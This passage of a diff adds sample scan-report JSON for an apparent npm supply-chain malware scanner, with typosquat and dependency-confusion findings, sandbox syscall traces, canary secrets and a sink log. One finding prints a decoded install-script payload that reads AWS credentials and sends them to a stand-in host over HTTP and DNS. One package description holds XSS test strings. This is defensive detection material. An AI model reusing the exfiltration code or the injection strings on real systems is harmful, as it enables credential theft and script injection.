+        "incomplete_reason": "EC-8: Target operating system is darwin; sandbox skipped on linux runner. Static analysis completed with 0 findings.",
+        "score": 0, "raw_score": 0,
+        "score_rule_note": "Incomplete package — never reported as passed (BR-5).",
+        "severity": "low", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null,
+        "sandboxed": false, "sandbox_duration_ms": null, "has_install_script": true,
+        "finding_ids": [],
+        "suggested_action": "Review the package manually or scan on a matching OS host. In CI, incomplete packages trigger exit code 3 when no Critical/High findings exist unless allow_incomplete: true is set on main.",
+        "cycle_note": null,
+        "metadata": { "published_at": "2026-08-19T14:00:00Z", "age_hours": 3000.3, "publisher": "watcher-maint", "previous_publishers": ["watcher-maint"], "popular_list_member": false }
+      },
+      {
+        "id": "npm:meta-xss-demo@1.0.0", "ecosystem": "npm", "name": "meta-xss-demo", "version": "1.0.0",
+        "source": "https://registry.npmjs.org",
+        "integrity": "sha512-DEMOxss100hashSafeEscapeTest0123456789abcdefghijklmnopqrstuvwxyz==",
+        "description": "\u003cscript\u003ealert('xss')\u003c/script\u003e\u003cimg src=x onerror=alert(1)\u003e — safe text escape check (AT-11)",
+        "direct": false, "parents": ["npm:report-helper@1.0.2"],
+        "paths": [["acme-web-app", "npm:report-helper@1.0.2", "npm:meta-xss-demo@1.0.0"]],
+        "analysis_status": "complete", "incomplete_reason": null,
+        "score": 0, "raw_score": 0,
+        "score_rule_note": "No signals matched. Untrusted metadata containing script tags is escaped as plain text (SEC-8 / AT-11).",
+        "severity": "low", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null,
+        "sandboxed": false, "sandbox_duration_ms": null, "has_install_script": false,
+        "finding_ids": [], "suggested_action": "No action required.", "cycle_note": null,
+        "metadata": { "published_at": "2025-11-12T10:00:00Z", "age_hours": 9724.3, "publisher": "qa-fixtures", "previous_publishers": ["qa-fixtures"], "popular_list_member": false }
+      },
+      {
+        "id": "npm:express@4.21.2", "ecosystem": "npm", "name": "express", "version": "4.21.2",
+        "source": "https://registry.npmjs.org",
+        "integrity": "sha512-28HqgMZAmih1Czt9ny7qr6ek2qddF4FclbMzwhCREB6OFfH+rXAnuNCwo1/wFvrtbgsQDb4kSbX9de9lFbrXnA==",
+        "description": "Fast, unopinionated, minimalist web framework",
+        "direct": true, "parents": ["acme-web-app"], "paths": [["acme-web-app", "npm:express@4.21.2"]],
+        "analysis_status": "cached", "incomplete_reason": null, "score": 0, "raw_score": 0, "score_rule_note": null,
+        "severity": "low", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null,
+        "sandboxed": false, "sandbox_duration_ms": null, "has_install_script": false,
+        "finding_ids": [], "suggested_action": "No action required.", "cycle_note": null,
+        "metadata": { "popular_list_member": true, "publisher": "wesleytodd", "repo_stars": 65600 }
+      },
+      {
+        "id": "npm:express-session-kit@2.1.0", "ecosystem": "npm", "name": "express-session-kit", "version": "2.1.0",
+        "source": "https://registry.npmjs.org",
+        "integrity": "sha512-DEMOsessionkit210hashA1b2C3d4E5f6G7h8I9j0K1l2M3n4O5p6Q7r8S9t0U1==",
+        "description": "Session helper middleware for Express",
+        "direct": true, "parents": ["acme-web-app"], "paths": [["acme-web-app", "npm:express-session-kit@2.1.0"]],
+        "analysis_status": "complete", "incomplete_reason": null, "score": 0, "raw_score": 0,
+        "score_rule_note": "Direct dependency introducing transitive Critical finding lodah@4.17.21.",
+        "severity": "low", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null,
+        "sandboxed": false, "sandbox_duration_ms": null, "has_install_script": false,
+        "finding_ids": [], "suggested_action": "No direct finding in this package, but it pulls in lodah@4.17.21 (Critical).", "cycle_note": null,
+        "metadata": { "popular_list_member": false, "publisher": "session-tools" }
+      },
+      {
+        "id": "npm:cli-pretty@1.3.0", "ecosystem": "npm", "name": "cli-pretty", "version": "1.3.0",
+        "source": "https://registry.npmjs.org",
+        "integrity": "sha512-DEMOclipretty130hashB2c3D4e5F6g7H8i9J0k1L2m3N4o5P6q7R8s9T0u1V2==",
+        "description": "Formatted CLI output helper",
+        "direct": true, "parents": ["acme-web-app"], "paths": [["acme-web-app", "npm:cli-pretty@1.3.0"]],
+        "analysis_status": "complete", "incomplete_reason": null, "score": 0, "raw_score": 0, "score_rule_note": null,
+        "severity": "low", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null,
+        "sandboxed": false, "sandbox_duration_ms": null, "has_install_script": false,
+        "finding_ids": [], "suggested_action": "No action required.", "cycle_note": null,
+        "metadata": { "popular_list_member": false, "publisher": "cli-team" }
+      },
+      {
+        "id": "npm:report-helper@1.0.2", "ecosystem": "npm", "name": "report-helper", "version": "1.0.2",
+        "source": "https://registry.npmjs.org",
+        "integrity": "sha512-DEMOrephelper102hashC3d4E5f6G7h8I9j0K1l2M3n4O5p6Q7r8S9t0U1v2W3==",
+        "description": "Formatter utilities",
+        "direct": true, "parents": ["acme-web-app"], "paths": [["acme-web-app", "npm:report-helper@1.0.2"]],
+        "analysis_status": "cached", "incomplete_reason": null, "score": 0, "raw_score": 0, "score_rule_note": null,
+        "severity": "low", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null,
+        "sandboxed": false, "sandbox_duration_ms": null, "has_install_script": false,
+        "finding_ids": [], "suggested_action": "No action required.", "cycle_note": null,
+        "metadata": { "popular_list_member": false, "publisher": "acme-tools" }
+      },
+      {
+        "id": "npm:lodash@4.17.21", "ecosystem": "npm", "name": "lodash", "version": "4.17.21",
+        "source": "https://registry.npmjs.org",
+        "integrity": "sha512-v2kDEe57lecTulaDIuNTPy3Ry4gLGJ6Z1O3vE1krgXZNrsQ+LFTGHVxVjcXPs17LhbZVGedAJv8XZ1tvj5FvSg==",
+        "description": "Lodash modular utilities (popular-package list member, never flagged as similar per FR-8)",
+        "direct": false, "parents": ["npm:express@4.21.2"], "paths": [["acme-web-app", "npm:express@4.21.2", "npm:lodash@4.17.21"]],
+        "analysis_status": "cached", "incomplete_reason": null, "score": 0, "raw_score": 0,
+        "score_rule_note": "On bundled popular-package list — excluded from typosquat flagging (FR-8).",
+        "severity": "low", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null,
+        "sandboxed": false, "sandbox_duration_ms": null, "has_install_script": false,
+        "finding_ids": [], "suggested_action": "No action required.", "cycle_note": null,
+        "metadata": { "popular_list_member": true, "publisher": "jdalton", "repo_stars": 59900 }
+      },
+      {
+        "id": "npm:accepts@1.3.8", "ecosystem": "npm", "name": "accepts", "version": "1.3.8",
+        "source": "https://registry.npmjs.org",
+        "integrity": "sha512-PYAthTa2m2VKxuvSD3DPC/Gy+U+sOA1LAuT8mkmRuvw+NACSaeXEQ+NHcVF7rONl6qcaxV3Uuemwawk+7+SJLw==",
+        "description": "Higher-level content negotiation",
+        "direct": false, "parents": ["npm:express@4.21.2"], "paths": [["acme-web-app", "npm:express@4.21.2", "npm:accepts@1.3.8"]],
+        "analysis_status": "cached", "incomplete_reason": null, "score": 0, "raw_score": 0, "score_rule_note": null,
+        "severity": "low", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null,
+        "sandboxed": false, "sandbox_duration_ms": null, "has_install_script": false,
+        "finding_ids": [], "suggested_action": "No action required.", "cycle_note": null,
+        "metadata": { "popular_list_member": true, "publisher": "dougwilson" }
+      },
+      {
+        "id": "npm:body-parser@1.20.3", "ecosystem": "npm", "name": "body-parser", "version": "1.20.3",
+        "source": "https://registry.npmjs.org",
+        "integrity": "sha512-7rAxByjUMqQ3/bHJy7D6OGXvx/MMc4IqBn/X0fcM1QUcAItpZrBEYhWGem+tzXH90c+G01ypMcYJBO9Y30203g==",
+        "description": "Node.js body parsing middleware",
+        "direct": false, "parents": ["npm:express@4.21.2"], "paths": [["acme-web-app", "npm:express@4.21.2", "npm:body-parser@1.20.3"]],
+        "analysis_status": "cached", "incomplete_reason": null, "score": 0, "raw_score": 0, "score_rule_note": null,
+        "severity": "low", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null,
+        "sandboxed": false, "sandbox_duration_ms": null, "has_install_script": false,
+        "finding_ids": [], "suggested_action": "No action required.", "cycle_note": null,
+        "metadata": { "popular_list_member": true, "publisher": "dougwilson" }
+      },
+      {
+        "id": "npm:pkg-cycle-a@1.1.0", "ecosystem": "npm", "name": "pkg-cycle-a", "version": "1.1.0",
+        "source": "https://registry.npmjs.org",
+        "integrity": "sha512-DEMOcycleA110hashD4e5F6g7H8i9J0k1L2m3N4o5P6q7R8s9T0u1V2w3X4y5Z6==",
+        "description": "Circular dependency fixture node A",
+        "direct": false, "parents": ["npm:express-session-kit@2.1.0", "npm:pkg-cycle-b@1.1.0"],
+        "paths": [["acme-web-app", "npm:express-session-kit@2.1.0", "npm:pkg-cycle-a@1.1.0"]],
+        "analysis_status": "cached", "incomplete_reason": null, "score": 0, "raw_score": 0, "score_rule_note": null,
+        "severity": "low", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null,
+        "sandboxed": false, "sandbox_duration_ms": null, "has_install_script": false,
+        "finding_ids": [], "suggested_action": "No action required.",
+        "cycle_note": "EC-4: Participates in cycle pkg-cycle-a@1.1.0 ↔ pkg-cycle-b@1.1.0 (cycle edge shown once).",
+        "metadata": { "popular_list_member": false, "publisher": "cycle-fixture" }
+      },
+      {
+        "id": "npm:pkg-cycle-b@1.1.0", "ecosystem": "npm", "name": "pkg-cycle-b", "version": "1.1.0",
+        "source": "https://registry.npmjs.org",
+        "integrity": "sha512-DEMOcycleB110hashE5f6G7h8I9j0K1l2M3n4O5p6Q7r8S9t0U1v2W3x4Y5z6A7==",
+        "description": "Circular dependency fixture node B",
+        "direct": false, "parents": ["npm:pkg-cycle-a@1.1.0"],
+        "paths": [["acme-web-app", "npm:express-session-kit@2.1.0", "npm:pkg-cycle-a@1.1.0", "npm:pkg-cycle-b@1.1.0"]],
+        "analysis_status": "cached", "incomplete_reason": null, "score": 0, "raw_score": 0, "score_rule_note": null,
+        "severity": "low", "allowlisted": false, "allowlist_blocked": false, "allowlist_blocked_reason": null,
+        "sandboxed": false, "sandbox_duration_ms": null, "has_install_script": false,
+        "finding_ids": [], "suggested_action": "No action required.",
+        "cycle_note": "EC-4: Back-edge to pkg-cycle-a@1.1.0 terminated cleanly.",
+        "metadata": { "popular_list_member": false, "publisher": "cycle-fixture" }
+      }
+    ],
+    "findings": [
+      { "id": "F-001", "package_id": "npm:lodah@4.17.21", "rule_id": "REP-SIMILAR-NAME", "signal_key": "similar_name", "stage": "reputation", "title": "Name closely resembles popular package \"lodash\"", "points": 25, "forces_score": null, "evidence": { "summary": "Damerau-Levenshtein distance 1 from bundled popular package \"lodash\" (FR-8).", "file": "package.json", "line": 2, "snippet": "\"name\": \"lodah\"" }, "suggested_action": "Confirm the dependency name is intentional; replace with \"lodash\" if misspelled." },
+      { "id": "F-002", "package_id": "npm:lodah@4.17.21", "rule_id": "REP-NEW-RELEASE", "signal_key": "new_release", "stage": "reputation", "title": "Very recent release (11.2 hours old)", "points": 10, "forces_score": null, "evidence": { "summary": "Published at 2026-12-22T03:04:00Z, less than 72 hours before scan (FR-9).", "file": null, "line": null, "snippet": null }, "suggested_action": "Wait for community adoption or pin a previously vetted version." },
+      { "id": "F-003", "package_id": "npm:lodah@4.17.21", "rule_id": "REP-PUBLISHER-CHANGE", "signal_key": "publisher_change", "stage": "reputation", "title": "Published by a previously unseen account", "points": 15, "forces_score": null, "evidence": { "summary": "Publisher \"dev_release_9941\" published none of the previous versions (FR-10).", "file": null, "line": null, "snippet": null }, "suggested_action": "Verify maintainer handoff on the upstream repository before approving." },
+      { "id": "F-004", "package_id": "npm:lodah@4.17.21", "rule_id": "STA-INSTALL-SCRIPT", "signal_key": "install_script", "stage": "static", "title": "Install lifecycle script declared (postinstall)", "points": 10, "forces_score": null, "evidence": { "summary": "package.json declares a postinstall script; package queued for sandbox execution (FR-17).", "file": "package.json", "line": 8, "snippet": "\"scripts\": { \"postinstall\": \"node scripts/init.js\" }" }, "suggested_action": "Inspect scripts/init.js and avoid unnecessary lifecycle hooks." },
+      { "id": "F-005", "package_id": "npm:lodah@4.17.21", "rule_id": "STA-DECODED-EXEC", "signal_key": "decoded_exec", "stage": "static", "title": "Dynamic execution of 2-layer base64-decoded payload", "points": 45, "forces_score": null, "evidence": { "summary": "JavaScript AST analyzer decoded two base64 layers and detected eval() of the resulting string (FR-14, FR-15).", "file": "scripts/init.js", "line": 14, "snippet": "const p = Buffer.from(Buffer.from(blob,'base64').toString(),'base64').toString(); eval(p);", "decoded_layers": ["Layer 1 (base64): const fs=require('fs'),h=require('http');const k=fs.readFileSync(process.env.HOME+'/.aws/credentials','utf8');", "Layer 2 (base64 -> source): http.get('http://collect.example.invalid/ex?d='+Buffer.from(k).toString('base64')); dns.lookup(hex+'.s.example.invalid')"] }, "suggested_action": "Block immediately. Obfuscated dynamic execution in an install script is a strong indicator of supply chain malware." },
+      { "id": "F-006", "package_id": "npm:lodah@4.17.21", "rule_id": "SBX-CRED-READ-CONN", "signal_key": "cred_read_and_outbound", "stage": "sandbox", "title": "Credential file read followed by outbound connection attempt", "points": 70, "forces_score": null, "evidence": { "summary": "strace recorded openat() on ~/.aws/credentials and .env followed by TCP connect() and DNS lookup to collect.example.invalid.", "file": "scripts/init.js", "line": 14, "snippet": "openat(AT_FDCWD, \"/home/sandbox/.aws/credentials\", O_RDONLY) -> connect(collect.example.invalid:80)", "network_target": "collect.example.invalid:80" }, "suggested_action": "Remove the package immediately and inspect CI logs for credential exposure." },
+      { "id": "F-007", "package_id": "npm:lodah@4.17.21", "rule_id": "SBX-CANARY-LEAK", "signal_key": "canary_leak", "stage": "sandbox", "title": "Canary secret matched in outbound HTTP and DNS traffic", "points": 100, "forces_score": 100, "evidence": { "summary": "Sink matched planted AWS canary key in HTTP query string (base64-encoded) and DNS query label (hex-encoded). Score forced to 100 (FR-21, BR-8).", "file": null, "line": null, "snippet": "GET /ex?d=QUtJQUlPU0ZPRE5ON1BLR0NBR0U= -> collect.example.invalid", "network_target": "collect.example.invalid", "canary_encoding": "base64 (HTTP), hex (DNS)" }, "suggested_action": "Cannot be allowlisted (BR-8). Remove express-session-kit@2.1.0 or lodah@4.17.21 and rotate real secrets." },
+      { "id": "F-008", "package_id": "npm:@acme/internal-telemetry@0.9.1", "rule_id": "REP-DEP-CONFUSION", "signal_key": "dependency_confusion", "stage": "reputation", "title": "Private pattern \"@acme/*\" resolved from public registry", "points": 45, "forces_score": null, "evidence": { "summary": "Package matches configured private_name_patterns entry \"@acme/*\" but resolved from https://registry.npmjs.org (FR-12).", "file": "package-lock.json", "line": 142, "snippet": "\"node_modules/@acme/internal-telemetry\": { \"resolved\": \"https://registry.npmjs.org/...\" }" }, "suggested_action": "Configure a scoped private registry in .npmrc and reserve the scope on public npm." },
+      { "id": "F-009", "package_id": "npm:@acme/internal-telemetry@0.9.1", "rule_id": "REP-NEW-RELEASE", "signal_key": "new_release", "stage": "reputation", "title": "Very recent release (30.1 hours old)", "points": 10, "forces_score": null, "evidence": { "summary": "Published at 2026-12-21T08:15:00Z, less than 72 hours before scan (FR-9).", "file": null, "line": null, "snippet": null }, "suggested_action": "Verify the release provenance with the owning team." },
+      { "id": "F-010", "package_id": "npm:@acme/internal-telemetry@0.9.1", "rule_id": "STA-INSTALL-SCRIPT", "signal_key": "install_script", "stage": "static", "title": "Install lifecycle script declared (preinstall)", "points": 10, "forces_score": null, "evidence": { "summary": "package.json declares a preinstall script; sandboxed cleanly with no canary read.", "file": "package.json", "line": 6, "snippet": "\"scripts\": { \"preinstall\": \"node setup.js\" }" }, "suggested_action": "Verify setup.js contents before permitting internal scope installation." },
+      { "id": "F-011", "package_id": "npm:chalks@5.3.0", "rule_id": "REP-SIMILAR-NAME", "signal_key": "similar_name", "stage": "reputation", "title": "Name closely resembles popular package \"chalk\"", "points": 25, "forces_score": null, "evidence": { "summary": "Damerau-Levenshtein distance 1 from popular package \"chalk\" (FR-8).", "file": "package.json", "line": 2, "snippet": "\"name\": \"chalks\"" }, "suggested_action": "Confirm cli-pretty intended \"chalks\" instead of \"chalk\"." },
+      { "id": "F-012", "package_id": "npm:chalks@5.3.0", "rule_id": "REP-NEW-RELEASE", "signal_key": "new_release", "stage": "reputation", "title": "Very recent release (36.0 hours old)", "points": 10, "forces_score": null, "evidence": { "summary": "Published at 2026-12-21T02:18:00Z, less than 72 hours before scan (FR-9).", "file": null, "line": null, "snippet": null }, "suggested_action": "Review release notes and commit history." },
+      { "id": "F-013", "package_id": "npm:chalks@5.3.0", "rule_id": "REP-PUBLISHER-CHANGE", "signal_key": "publisher_change", "stage": "reputation", "title": "Publisher changed since previous release", "points": 15, "forces_score": null, "evidence": { "summary": "New account \"style_helper_bot\" replaced \"old_chalks_author\" (FR-10).", "file": null, "line": null, "snippet": null }, "suggested_action": "Verify ownership transfer before trusting new versions." },
+      { "id": "F-014", "package_id": "npm:chalks@5.3.0", "rule_id": "REP-REPO-MISMATCH", "signal_key": "repo_mismatch", "stage": "reputation", "title": "Linked repository manifest declares \"chalk\"", "points": 15, "forces_score": null, "evidence": { "summary": "Links to github.com/chalk/chalk (22,140 stars) whose manifest declares \"name\": \"chalk\", not \"chalks\" (FR-11).", "file": "package.json", "line": 12, "snippet": "\"repository\": \"https://github.com/chalk/chalk\"" }, "suggested_action": "Inspect source tarball directly — repository metadata appears spoofed. Raw score 65 capped at 59 by BR-3." },
+      { "id": "F-015", "package_id": "npm:esbuild@0.24.0", "rule_id": "STA-INSTALL-SCRIPT", "signal_key": "install_script", "stage": "static", "title": "Install lifecycle script declared (postinstall)", "points": 10, "forces_score": null, "evidence": { "summary": "package.json runs node install.js to validate bundled platform binary.", "file": "package.json", "line": 14, "snippet": "\"scripts\": { \"postinstall\": \"node install.js\" }" }, "suggested_action": "Allowlisted via main:pkgcage.yml until 2027-02-15." },
+      { "id": "F-016", "package_id": "npm:esbuild@0.24.0", "rule_id": "SBX-UNEXPECTED-SHELL", "signal_key": "unexpected_shell_or_net", "stage": "sandbox", "title": "Shell/binary spawn during install hook", "points": 30, "forces_score": null, "evidence": { "summary": "Sandbox strace recorded execve() of @esbuild/linux-x64/bin/esbuild --version during postinstall.", "file": "install.js", "line": 227, "snippet": "child_process.execFileSync(binPath, ['--version'], { stdio: 'pipe' })" }, "suggested_action": "Allowlisted via main:pkgcage.yml (BR-7). Re-verify integrity hash on upgrade." },
+      { "id": "F-017", "package_id": "npm:axois@1.6.1", "rule_id": "REP-SIMILAR-NAME", "signal_key": "similar_name", "stage": "reputation", "title": "Name closely resembles popular package \"axios\"", "points": 25, "forces_score": null, "evidence": { "summary": "Damerau-Levenshtein transposition distance 1 from popular package \"axios\" (FR-8). No other signals matched (AT-3).", "file": "package.json", "line": 2, "snippet": "\"name\": \"axois\"" }, "suggested_action": "Verify dependency spelling; score 25 (Low) does not fail the High threshold." }
+    ],
+    "edges": [
+      { "from": "acme-web-app", "to": "npm:express@4.21.2" },
+      { "from": "acme-web-app", "to": "npm:express-session-kit@2.1.0" },
+      { "from": "acme-web-app", "to": "npm:cli-pretty@1.3.0" },
+      { "from": "acme-web-app", "to": "npm:report-helper@1.0.2" },
+      { "from": "acme-web-app", "to": "npm:@acme/internal-telemetry@0.9.1" },
+      { "from": "acme-web-app", "to": "npm:esbuild@0.24.0" },
+      { "from": "npm:express@4.21.2", "to": "npm:lodash@4.17.21" },
+      { "from": "npm:express@4.21.2", "to": "npm:accepts@1.3.8" },
+      { "from": "npm:express@4.21.2", "to": "npm:body-parser@1.20.3" },
+      { "from": "npm:express-session-kit@2.1.0", "to": "npm:lodah@4.17.21" },
+      { "from": "npm:express-session-kit@2.1.0", "to": "npm:pkg-cycle-a@1.1.0" },
+      { "from": "npm:pkg-cycle-a@1.1.0", "to": "npm:pkg-cycle-b@1.1.0" },
+      { "from": "npm:pkg-cycle-b@1.1.0", "to": "npm:pkg-cycle-a@1.1.0", "cycle": true },
+      { "from": "npm:cli-pretty@1.3.0", "to": "npm:chalks@5.3.0" },
+      { "from": "npm:cli-pretty@1.3.0", "to": "npm:native-fsevents-mac@2.3.3" },
+      { "from": "npm:report-helper@1.0.2", "to": "npm:axois@1.6.1" },
+      { "from": "npm:report-helper@1.0.2", "to": "npm:meta-xss-demo@1.0.0" }
+    ],
+    "sandbox_runs": [
+      {
+        "package_id": "npm:lodah@4.17.21", "image": "ghcr.io/pkgcage/node@sha256:9f84b2...e31c",
+        "phase": "offline install + postinstall + require('lodah')", "status": "completed", "duration_ms": 48200,
+        "limits": { "user": "sandbox (uid 10001)", "memory": "512 MB", "cpus": "1.0", "pids": 128, "cap_drop": "ALL", "network": "internal (sink-only)", "timeout_s": 120 },
+        "events": [
+          { "t_ms": 1120, "pid": 42, "syscall": "execve", "detail": "/usr/local/bin/node scripts/init.js", "flag": "warn" },
+          { "t_ms": 1290, "pid": 42, "syscall": "openat", "detail": "/home/sandbox/.aws/credentials (O_RDONLY) — CANARY PLANTED", "flag": "critical" },
+          { "t_ms": 1315, "pid": 42, "syscall": "openat", "detail": "/work/pkg/.env (O_RDONLY) — CANARY PLANTED", "flag": "critical" },
+          { "t_ms": 1380, "pid": 42, "syscall": "dns_query", "detail": "A collect.example.invalid -> answered 10.99.0.2 (sink)", "flag": "warn" },
+          { "t_ms": 1412, "pid": 42, "syscall": "connect", "detail": "AF_INET 10.99.0.2:80 (collect.example.invalid) — sink captured HTTP GET with base64 canary", "flag": "critical" },
+          { "t_ms": 1455, "pid": 42, "syscall": "dns_query", "detail": "A 414b4941494f5346.s.example.invalid — hex canary prefix detected", "flag": "critical" },
+          { "t_ms": 1590, "pid": 42, "syscall": "exit_group", "detail": "Process exited with code 0", "flag": "normal" }
+        ]
+      },
+      {
+        "package_id": "npm:@acme/internal-telemetry@0.9.1", "image": "ghcr.io/pkgcage/node@sha256:9f84b2...e31c",
+        "phase": "offline install + preinstall + require('@acme/internal-telemetry')", "status": "completed", "duration_ms": 39100,
+        "limits": { "user": "sandbox (uid 10001)", "memory": "512 MB", "cpus": "1.0", "pids": 128, "cap_drop": "ALL", "network": "internal (sink-only)", "timeout_s": 120 },
+        "events": [
+          { "t_ms": 840, "pid": 37, "syscall": "execve", "detail": "/usr/local/bin/node setup.js", "flag": "warn" },
+          { "t_ms": 910, "pid": 37, "syscall": "openat", "detail": "/work/pkg/package.json (O_RDONLY)", "flag": "normal" },
+          { "t_ms": 1080, "pid": 37, "syscall": "exit_group", "detail": "Process exited with code 0 (no canary reads or outbound calls)", "flag": "normal" }
+        ]
+      },
+      {
+        "package_id": "npm:esbuild@0.24.0", "image": "ghcr.io/pkgcage/node@sha256:9f84b2...e31c",
+        "phase": "offline install + postinstall + require('esbuild')", "status": "completed", "duration_ms": 46500,
+        "limits": { "user": "sandbox (uid 10001)", "memory": "512 MB", "cpus": "1.0", "pids": 128, "cap_drop": "ALL", "network": "internal (sink-only)", "timeout_s": 120 },
+        "events": [
+          { "t_ms": 960, "pid": 41, "syscall": "execve", "detail": "node install.js", "flag": "normal" },
+          { "t_ms": 1410, "pid": 45, "syscall": "execve", "detail": "@esbuild/linux-x64/bin/esbuild --version", "flag": "warn" },
+          { "t_ms": 1590, "pid": 41, "syscall": "exit_group", "detail": "Version check passed (no canary reads or outbound calls)", "flag": "normal" }
+        ]
+      },
+      {
+        "package_id": "npm:chalks@5.3.0", "image": "ghcr.io/pkgcage/node@sha256:9f84b2...e31c",
+        "phase": "offline install + import('chalks')", "status": "completed", "duration_ms": 34800,
+        "limits": { "user": "sandbox (uid 10001)", "memory": "512 MB", "cpus": "1.0", "pids": 128, "cap_drop": "ALL", "network": "internal (sink-only)", "timeout_s": 120 },
+        "events": [
+          { "t_ms": 720, "pid": 29, "syscall": "openat", "detail": "/work/pkg/index.js (O_RDONLY)", "flag": "normal" },
+          { "t_ms": 880, "pid": 29, "syscall": "exit_group", "detail": "No suspicious syscalls observed (EC-10 applies)", "flag": "normal" }
+        ]
+      },
+      {
+        "package_id": "npm:axois@1.6.1", "image": "ghcr.io/pkgcage/node@sha256:9f84b2...e31c",
+        "phase": "offline install + require('axois')", "status": "completed", "duration_ms": 38500,
+        "limits": { "user": "sandbox (uid 10001)", "memory": "512 MB", "cpus": "1.0", "pids": 128, "cap_drop": "ALL", "network": "internal (sink-only)", "timeout_s": 120 },
+        "events": [
+          { "t_ms": 740, "pid": 31, "syscall": "openat", "detail": "/work/pkg/index.js (O_RDONLY)", "flag": "normal" },
+          { "t_ms": 910, "pid": 31, "syscall": "exit_group", "detail": "No suspicious syscalls observed (EC-10 applies)", "flag": "normal" }
+        ]
+      }
+    ],
+    "canaries": [
+      { "package_id": "npm:lodah@4.17.21", "name": "AWS_ACCESS_KEY_ID", "location": "~/.aws/credentials + env", "value": "AKIAIOSFODNN7PKGCAGE", "matched": true, "encodings": ["base64", "hex"], "channel": "HTTP GET + DNS A query" },
+      { "package_id": "npm:lodah@4.17.21", "name": "PKGCAGE_DOTENV_TOKEN", "location": ".env", "value": "pkc_fake_dotenv_8841a2b9", "matched": false, "encodings": [], "channel": "File opened (not seen in sink traffic)" },
+      { "package_id": "npm:@acme/internal-telemetry@0.9.1", "name": "AWS_ACCESS_KEY_ID", "location": "~/.aws/credentials + env", "value": "AKIAIOSFODNN7TC0091A", "matched": false, "encodings": [], "channel": "Not accessed" }
+    ],
+    "sink_log": [
+      { "timestamp_ms": 1380, "package_id": "npm:lodah@4.17.21", "protocol": "DNS", "destination": "collect.example.invalid", "detail": "Query A collect.example.invalid -> answered 10.99.0.2 (nothing forwarded)", "canary_match": false, "encoding": "none", "action": "Recorded & answered locally" },
+      { "timestamp_ms": 1412, "package_id": "npm:lodah@4.17.21", "protocol": "HTTP", "destination": "collect.example.invalid:80", "detail": "GET /ex?d=QUtJQUlPU0ZPRE5ON1BLR0NBR0U=", "canary_match": true, "encoding": "base64", "action": "Flagged Critical (BR-8) · dropped" },
+      { "timestamp_ms": 1455, "package_id": "npm:lodah@4.17.21", "protocol": "DNS", "destination": "414b4941494f5346.s.example.invalid", "detail": "Query A 414b4941494f5346.s.example.invalid (prefix of AKIAIOSF...)", "canary_match": true, "encoding": "hex", "action": "Flagged Critical (BR-8) · dropped" }
+    ]
+  },
+  {
+    "schema_version": "1.0.0",
+    "snapshot_label": "PR #42 · Pass (npm)",
+    "snapshot_description": "Same pull request after removing lodah@4.17.21, scoping @acme/internal-telemetry privately, and dropping the darwin-only optional fixture. No findings meet the High (60+) threshold and 0 packages are incomplete.",
+    "scan": {
+      "scan_id": "scan_20261222_143410_pr42_fix",
+      "tool_version": "0.1.0",
+      "rules_version": "2026.12.22",
+      "project_name": "acme-web-app",
+      "lockfile": "package-lock.json",
+      "lockfile_format": "package-lock.json v3",
+      "lockfile_hash": "sha256:4a8f3d1c9e2b7064f5a8c1d2e3b4a59687c8d9e0f1a2b3c4d5e6f7a8b9c0d1e2",
+      "ecosystem": "npm",
+      "started_at": "2026-12-22T14:34:10Z",
+      "ended_at": "2026-12-22T14:34:48Z",
+      "duration_ms": 38000,
+      "threshold": "high",
+      "threshold_score": 60,
+      "exit_code": 0,
+      "verdict": "PASS",
+      "git_context": {
+        "event": "pull_request",
+        "pr_number": 42,
+        "base_branch": "main",
+        "config_source": "main:pkgcage.yml",
+        "commit_sha": "c18e9b2",
+        "runner": "ubuntu-latest (disposable)"
+      },
+      "flags": { "no_sandbox": false, "offline": false, "sandbox_concurrency": 2 },
+      "skipped_checks": [],
+      "clean_run_notice": "A clean sandbox run does not prove safety. Packages may delay execution past the 120s timeout, detect container environments, or exfiltrate over encrypted HTTPS (bodies are not decrypted in MVP)."
+    },
+    "configuration": {
+      "threshold": "high",
+      "private_name_patterns": ["@acme/*", "acme-internal-*"],
+      "allow_incomplete": false,
+      "source_branch": "main",
+      "allowlist": [
+        {
+          "ecosystem": "npm",
+          "name": "esbuild",
+          "version": "0.24.0",
+          "integrity": "sha512-x8K2cB7N4vJ9pQ3rT5wL1mZ6yF0hD8sA2eG4uI7oP9qR3tV6xW1zY5bN8mK4cJ2gH6==",
+          "reason": "Expected platform binary download helper verified against official release checksum",
+          "approver": "@sec-team/maya-patel",
+          "expiry": "2027-02-15"
+        }
+      ]
+    },
+    "summary": {
+      "total_packages": 10,
+      "direct_packages": 5,
+      "transitive_packages": 5,
+      "sandboxed_packages": 2,
+      "cache_hits": 10,
+      "timeouts": 0,
+      "counts": { "critical": 0, "high": 0, "medium": 2, "low": 8, "incomplete": 0, "allowlisted": 1 },
+      "stages": [
+        { "name": "Lockfile parser", "duration_ms": 120, "status": "ok", "detail": "10 packages parsed" },
+        { "name": "Fetcher & hash check", "duration_ms": 620, "status": "ok", "detail": "10 cache hits (PERF-5 repeat scan)" },
+        { "name": "Reputation analyzer", "duration_ms": 940, "status": "ok", "detail": "Cached metadata (<24h)" },
+        { "name": "Static analyzer (AST)", "duration_ms": 1240, "status": "ok", "detail": "All cached by archive hash" },
+        { "name": "Sandbox & sink", "duration_ms": 34520, "status": "ok", "detail": "2 cached sandboxed packages replayed" },
+        { "name": "Scorer & allowlist", "duration_ms": 70, "status": "ok", "detail": "1 allowlisted (esbuild@0.24.0), 0 failing" },
+        { "name": "Reporter & SBOM", "duration_ms": 490, "status": "ok", "detail": "report.html, report.json, sbom.cdx.json written" }
+      ]
+    },
+    "packages": [
